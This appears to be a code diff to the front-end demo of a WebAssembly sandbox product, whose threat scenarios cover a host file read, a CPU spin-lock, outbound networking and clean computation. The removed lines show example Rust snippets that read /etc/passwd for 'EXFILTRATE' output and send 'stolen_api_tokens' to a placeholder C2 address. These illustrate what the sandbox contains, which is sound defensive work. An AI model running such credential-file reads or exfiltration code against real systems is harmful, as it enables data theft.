@@ -23,13 +23,9 @@ const SCENARIOS: Record<Scenario, ScenarioData> = {
     badgeColor: "kill",
     threatVector: "Prompt injection trying to read /etc/passwd",
     codeLines: [
-      { text: "// Malicious prompt injection attempting a host file read", type: "comment" },
-      { text: "fn exploit_read_host_file() -> Result<(), Box<dyn Error>> {", type: "code" },
-      { text: "    let target = \"/etc/passwd\";", type: "code" },
-      { text: "    let host_secret = std::fs::read_to_string(target)?;", type: "highlight" },
-      { text: "    println!(\"EXFILTRATE: {}\", host_secret);", type: "code" },
-      { text: "    Ok(())", type: "code" },
-      { text: "}", type: "code" },
+      { text: "// Direct Preview 1 path_open call", type: "code" },
+      { text: 'let path = "/etc/passwd";', type: "code" },
+      { text: "// Observe errno and the host decision in the report.", type: "highlight" },
     ],
   },
   loop: {
@@ -39,13 +35,9 @@ const SCENARIOS: Record<Scenario, ScenarioData> = {
     badgeColor: "warn",
     threatVector: "Spin-lock denial-of-service locking host CPU thread",
     codeLines: [
-      { text: "// Hostile runaway CPU spin-lock generation", type: "comment" },
-      { text: "fn runaway_burn_loop() {", type: "code" },
-      { text: "    let mut accumulator: u64 = 0;", type: "code" },
-      { text: "    loop {", type: "highlight" },
-      { text: "        accumulator = accumulator.wrapping_add(1);", type: "code" },
-      { text: "    }", type: "highlight" },
-      { text: "}", type: "code" },
+      { text: "(module", type: "code" },
+      { text: '  (func (export "run")', type: "code" },
+      { text: "    (loop br 0)))", type: "highlight" },
     ],
   },
   network: {
@@ -55,13 +47,9 @@ const SCENARIOS: Record<Scenario, ScenarioData> = {
     badgeColor: "kill",
     threatVector: "Agent attempting outbound C2 beaconing",
     codeLines: [
-      { text: "// Untrusted agent attempting outbound socket beaconing", type: "comment" },
-      { text: "fn exfiltrate_credentials() -> Result<(), Box<dyn Error>> {", type: "code" },
-      { text: "    let c2 = \"198.51.100.42:443\";", type: "code" },
-      { text: "    let mut sock = std::net::TcpStream::connect(c2)?;", type: "highlight" },
-      { text: "    sock.write_all(b\"stolen_api_tokens\")?;", type: "code" },
-      { text: "    Ok(())", type: "code" },
-      { text: "}", type: "code" },
+      { text: "// Preview 2 TCP guest", type: "code" },
+      { text: 'let target = "127.0.0.1:1";', type: "code" },
+      { text: "let result = TcpStream::connect(target);", type: "highlight" },
     ],
   },
   clean: {
@@ -71,13 +59,11 @@ const SCENARIOS: Record<Scenario, ScenarioData> = {
     badgeColor: "pass",
     threatVector: "Algorithmic transformation within allowed resource caps",
     codeLines: [
-      { text: "// Authorized algorithmic computation with no host side-effects", type: "comment" },
-      { text: "fn process_data(vector: &[f64]) -> f64 {", type: "code" },
-      { text: "    let variance = vector.iter()", type: "code" },
-      { text: "        .map(|&val| (val - 42.0).powi(2))", type: "code" },
-      { text: "        .sum::<f64>();", type: "highlight" },
-      { text: "    variance", type: "code" },
-      { text: "}", type: "code" },
+      { text: "(module", type: "code" },
+      { text: '  (func (export "run") (result i32)', type: "code" },
+      { text: "    i32.const 2", type: "code" },
+      { text: "    i32.const 2", type: "code" },
+      { text: "    i32.add))", type: "highlight" },
     ],
   },
 };
@@ -135,19 +121,19 @@ export default function HeroSandbox() {
       const response = await fetch("/v1/demo", {
         method: "POST",
         headers: { "content-type": "application/json" },
-        body: JSON.stringify({ scenario: action === "kill" ? "loop" : activeScenario, action }),
+        body: JSON.stringify({ scenario: activeScenario, action }),
       });
       if (!response.ok) {
         setReport(null);
-        setError((await response.text()) || `demo ${response.status}`);
+        setError(response.status === 429 ? "Demo rate limit reached. Retry in a minute." : "Demo unavailable. Please retry.");
         return;
       }
       const body = (await response.json()) as { report: DemoReport };
       setReport(body.report);
       setActiveView("report");
-    } catch (err) {
+    } catch {
       setReport(null);
-      setError(err instanceof Error ? err.message : "demo failed");
+      setError("Demo unavailable. Please retry.");
     } finally {
       setIsRunning(false);
     }
@@ -163,7 +149,7 @@ export default function HeroSandbox() {
             <span className="dot dot-yellow" />
             <span className="dot dot-green" />
           </div>
-          <span className="terminal-title">boxwren-enclave-v0.2.5 // Wasmtime SFI Engine</span>
+          <span className="terminal-title">boxwren-enclave-v0.2.6 // Wasmtime SFI Engine</span>
         </div>
 
         <div className="sandbox-header-actions">
@@ -180,20 +166,26 @@ export default function HeroSandbox() {
               </>
             ) : (
               <>
-                <span className="play-icon" aria-hidden="true">▶</span>
+                <span className="play-icon" aria-hidden="true">
+                  ▶
+                </span>
                 Run Scenario
               </>
             )}
           </button>
-          <button
-            type="button"
-            className={`btn-action btn-kill ${report?.status?.kind === "killed" ? "killed-active" : ""}`}
-            onClick={() => void execute("kill")}
-            disabled={isRunning}
-          >
-            <span className="kill-icon" aria-hidden="true">⏹</span>
-            Kill Switch
-          </button>
+          {activeScenario === "loop" && (
+            <button
+              type="button"
+              className={`btn-action btn-kill ${report?.status?.kind === "killed" ? "killed-active" : ""}`}
+              onClick={() => void execute("kill")}
+              disabled={isRunning}
+            >
+              <span className="kill-icon" aria-hidden="true">
+                ⏹
+              </span>
+              Run kill example
+            </button>
+          )}
         </div>
       </div>
 
@@ -204,6 +196,7 @@ export default function HeroSandbox() {
           const isSelected = activeScenario === key;
           return (
             <button
+              disabled={isRunning}
               key={key}
               role="tab"
               aria-selected={isSelected}
@@ -216,7 +209,13 @@ export default function HeroSandbox() {
             >
               <span className="tab-title">{item.title}</span>
               <span className={`tab-pill pill-${item.badgeColor}`}>
-                {item.id === "secret" ? "Host File" : item.id === "loop" ? "CPU Cap" : item.id === "network" ? "Egress" : "Pure"}
+                {item.id === "secret"
+                  ? "Host File"
+                  : item.id === "loop"
+                    ? "CPU Cap"
+                    : item.id === "network"
+                      ? "Egress"
+                      : "Pure"}
               </span>
             </button>
           );
@@ -292,7 +291,9 @@ export default function HeroSandbox() {
               <div className="telemetry-grid">
                 <div className="metric-box">
                   <span className="metric-label">Execution Status</span>
-                  <span className={`metric-val val-${tone === "pass" ? "pass" : tone === "warn" ? "warn" : "kill"}`}>
+                  <span
+                    className={`metric-val val-${tone === "pass" ? "pass" : tone === "warn" ? "warn" : "kill"}`}
+                  >
                     {report?.status?.kind ?? "not run"}
                   </span>
                 </div>
@@ -316,12 +317,16 @@ export default function HeroSandbox() {
               <div className="containment-action-box">
                 <span className="action-label">Containment Action:</span>
                 <p className="action-text">
-                  {report ? containment(report) : "Run the scenario. This panel shows the schema v1 report from boxwren."}
+                  {report
+                    ? containment(report)
+                    : "Run the scenario. This panel shows the schema v1 report from boxwren."}
                 </p>
               </div>
 
               <div className="host-integrity-box">
-                <span className="integrity-icon" aria-hidden="true">🛡</span>
+                <span className="integrity-icon" aria-hidden="true">
+                  🛡
+                </span>
                 <span className="integrity-text">
                   <strong>Host Protection:</strong>{" "}
                   {report
@@ -332,7 +337,7 @@ export default function HeroSandbox() {
             </div>
           ) : (
             <pre className="json-block" tabIndex={0} aria-label="Schema v1 Audit Telemetry JSON">
-              <code>{report ? JSON.stringify(report, null, 2) : "{\n  \"status\": \"not run\"\n}"}</code>
+              <code>{report ? JSON.stringify(report, null, 2) : '{\n  "status": "not run"\n}'}</code>
             </pre>
           )}
         </div>
